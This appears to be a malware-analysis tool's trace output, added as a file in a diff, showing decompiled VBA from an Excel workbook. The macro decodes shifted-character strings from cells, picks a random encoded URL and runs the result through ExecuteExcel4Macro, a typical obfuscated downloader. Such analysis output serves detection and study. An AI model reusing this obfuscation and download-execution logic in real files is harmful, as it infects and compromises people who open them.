@@ -1,0 +1,71 @@
+PCODE:project                                    , Decode          , project=1 source=xl/vbaProject.bin
+PCODE:ThisWorkbook                              , Decode          , compiled_size=827, body_size=14, lines=1, instructions=1
+PCODE:Sheet1                                    , Decode          , compiled_size=3764, body_size=902, lines=51, instructions=198
+PCODE:Sheet1:intuis:0                           , Decompiled      , Sub intuis
+PCODE:Sheet1:intuis:1                           , Decompiled      , ko = ""
+PCODE:Sheet1:intuis:2                           , Decompiled      , End Sub
+PCODE:Sheet1:printerSave:3                      , Decompiled      , Sub printerSave
+PCODE:Sheet1:printerSave:4                      , Declaration     , s As String
+PCODE:Sheet1:printerSave:5                      , Decompiled      , d1 = rs((int (((((8 - 6) + 1)) * Rnd) + 6)))
+PCODE:Sheet1:printerSave:6                      , Decompiled      , d2 = rs((int (((((8 - 6) + 1)) * Rnd) + 6)))
+PCODE:Sheet1:printerSave:7                      , Decompiled      , d3 = rs((int (((((8 - 6) + 1)) * Rnd) + 6)))
+PCODE:Sheet1:printerSave:8                      , Decompiled      , For i = 1112 To 1116
+PCODE:Sheet1:printerSave:9                      , Decompiled      , Do
+PCODE:Sheet1:printerSave:10                     , Decompiled      , fl = de(Cells(i, 1), (int (((((4 - 1) + 1)) * Rnd) + 1)))
+PCODE:Sheet1:printerSave:11                     , Decompiled      , Loop Until (Right(fl, 1) = ")")
+PCODE:Sheet1:printerSave:12                     , Decompiled      , s = fl
+PCODE:Sheet1:printerSave:13                     , Decompiled      , ExecuteExcel4Macro((repl("$", d3, "X", GSs, repl(";", d1, "\'", d2, s))))
+PCODE:Sheet1:printerSave:15                     , Decompiled      , fl = ""
+PCODE:Sheet1:printerSave:16                     , Decompiled      , Next
+PCODE:Sheet1:printerSave:17                     , Decompiled      , End Sub
+PCODE:Sheet1:GSs:18                             , Decompiled      , Function GSs
+PCODE:Sheet1:GSs:19                             , Declaration     , urs As String
+PCODE:Sheet1:GSs:19                             , Declaration     , F As Integer
+PCODE:Sheet1:GSs:20                             , Decompiled      , g = 720
+PCODE:Sheet1:GSs:20                             , Decompiled      , gg = 1008
+PCODE:Sheet1:GSs:21                             , Decompiled      , i = (int (((((gg - g) + 1)) * Rnd) + g))
+PCODE:Sheet1:GSs:22                             , Decompiled      , For j = 1 To 4
+PCODE:Sheet1:GSs:23                             , Decompiled      , If (IsEmpty(Cells(i, j)) = 0) Then
+PCODE:Sheet1:GSs:24                             , Decompiled      , urs = Cells(i, j)
+PCODE:Sheet1:GSs:25                             , Decompiled      , F = j
+PCODE:Sheet1:GSs:26                             , Decompiled      , Exit For
+PCODE:Sheet1:GSs:27                             , Decompiled      , End If
+PCODE:Sheet1:GSs:28                             , Decompiled      , Next
+PCODE:Sheet1:GSs:29                             , Decompiled      , GSs = de(urs, F)
+PCODE:Sheet1:GSs:30                             , Decompiled      , End Function
+PCODE:Sheet1:de:31                              , Decompiled      , Function de
+PCODE:Sheet1:de:32                              , Declaration     , ab As Byte
+PCODE:Sheet1:de:33                              , Decompiled      , ab = StrConv(a, vbFromUnicode)
+PCODE:Sheet1:de:34                              , Decompiled      , For Each s In ab
+PCODE:Sheet1:de:35                              , Decompiled      , de = (de & Chr((s + B)))
+PCODE:Sheet1:de:36                              , Decompiled      , Next
+PCODE:Sheet1:de:37                              , Decompiled      , End Function
+PCODE:Sheet1:rs:38                              , Decompiled      , Function rs
+PCODE:Sheet1:rs:39                              , Declaration     , X As Long
+PCODE:Sheet1:rs:40                              , Decompiled      , For X = 1 To Length
+PCODE:Sheet1:rs:41                              , Decompiled      , rs = (rs & MID("0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz",RANDBETWEEN(1,62),1))
+PCODE:Sheet1:rs:42                              , Decompiled      , Next
+PCODE:Sheet1:rs:43                              , Decompiled      , End Function
+PCODE:Sheet1:repl:44                            , Decompiled      , Function repl
+PCODE:Sheet1:repl:45                            , Decompiled      , repl = Replace(y, a1, a2)
+PCODE:Sheet1:repl:45                            , Decompiled      , repl = Replace(repl, a3, a4)
+PCODE:Sheet1:repl:46                            , Decompiled      , End Function
+PCODE:Sheet1:formsA_Layout:48                   , Decompiled      , Sub formsA_Layout
+PCODE:Sheet1:formsA_Layout:49                   , Decompiled      , printerSave()
+PCODE:Sheet1:formsA_Layout:50                   , Decompiled      , End Sub
+PCODE:Sheet1:printerSave:5                       , CallEvaluation    , rs((int (((((8 - 6) + 1)) * Rnd) + 6)))
+PCODE:Sheet1:printerSave:6                       , CallEvaluation    , rs((int (((((8 - 6) + 1)) * Rnd) + 6)))
+PCODE:Sheet1:printerSave:7                       , CallEvaluation    , rs((int (((((8 - 6) + 1)) * Rnd) + 6)))
+PCODE:Sheet1:printerSave:8                       , FullEvaluation    , i -> 1112
+PCODE:Sheet1:printerSave:10                      , CallEvaluation    , de("FC%FPKRJ?BO%PB>O@E%\u{1f}al\u{1f})DBQ+TLOHPM>@B%.&&&)\u{1d})@ILPB%QORB&&", (int (((((4 - 1) + 1)) * Rnd) + 1)))
+PCODE:Sheet1:printerSave:13                      , HostAction        , ExecuteExcel4Macro((repl("$", d3, "X", GSs, repl(";", d1, "\'", d2, s))))
+PCODE:Sheet1:GSs:22                              , FullEvaluation    , j -> 1
+PCODE:Sheet1:GSs:24                              , PartialEvaluation , Cells(i, j)
+PCODE:Sheet1:GSs:29                              , FullEvaluation    , F -> 1
+PCODE:Sheet1:GSs:29                              , CallEvaluation    , de(urs, 1)
+PCODE:Sheet1:de:33                               , PartialEvaluation , StrConv(a, vbFromUnicode)
+PCODE:Sheet1:de:35                               , PartialEvaluation , Chr((s + B))
+PCODE:Sheet1:rs:40                               , FullEvaluation    , X -> 1
+PCODE:Sheet1:repl:45                             , PartialEvaluation , Replace(y, a1, a2)
+PCODE:Sheet1:repl:45                             , PartialEvaluation , Replace(repl, a3, a4)
+PCODE:Sheet1:formsA_Layout:49                    , CallEvaluation    , printerSave()
